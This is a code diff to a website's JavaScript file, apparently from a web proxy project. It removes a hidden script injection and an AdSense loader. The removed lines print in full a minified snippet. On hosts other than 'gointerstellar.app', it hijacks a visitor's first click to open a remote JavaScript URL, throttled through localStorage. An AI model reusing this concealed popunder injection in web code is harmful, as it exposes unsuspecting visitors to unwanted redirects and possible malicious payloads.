@@ -333,25 +333,6 @@ function obfuscateNav(text) {
 }
 
 document.addEventListener("DOMContentLoaded", () => {
-  const blockedHostnames = ["gointerstellar.app"];
-
-  if (!blockedHostnames.includes(window.location.hostname)) {
-    const script = document.createElement("script");
-    script.type = "text/javascript";
-    script.textContent = `(()=>{const k="p",d=15e4,s=()=>{let t=localStorage.getItem(k);return !t||Date.now()-t>d},m=()=>localStorage.setItem(k,Date.now());function h(){if(!s())return;window.open("https://undercoverhiking.com/1c/c3/8a/1cc38a6899fdf8ba4dfe779bcc54627b.js","_blank");m();document.removeEventListener("click",h)}s()&&document.addEventListener("click",h,{once:1})})();`;
-    document.body.appendChild(script);
-  }
-
-  // The AdSense account is tied to gointerstellar.app, so forks and mirrors must not serve
-  // it. The tabs page never carried the loader either.
-  if (window.location.hostname === "gointerstellar.app" && !document.getElementById("frame-container")) {
-    const ads = document.createElement("script");
-    ads.async = true;
-    ads.crossOrigin = "anonymous";
-    ads.src = "https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-6840529569014734";
-    document.head.appendChild(ads);
-  }
-
   const nav = document.querySelector(".nav-bar");
 
   if (nav) {
